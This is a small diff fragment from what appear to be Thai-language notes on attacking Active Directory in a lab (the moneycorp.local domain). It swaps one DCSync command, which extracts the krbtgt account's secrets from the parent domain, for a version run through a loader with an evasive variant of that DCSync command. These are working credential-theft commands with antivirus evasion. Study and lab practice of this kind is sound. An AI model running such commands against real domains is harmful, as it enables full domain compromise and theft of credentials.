@@ -94,7 +94,7 @@ Rubeus.exe asktgs
 
 ```powershell
 # DCSync จาก parent domain หลังได้ EA แล้ว
-SafetyKatz.exe "lsadump::dcsync /user:mcorp\krbtgt /domain:moneycorp.local" "exit"
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /user:mcorp\krbtgt /domain:moneycorp.local" "exit"
 ```
 
 ---
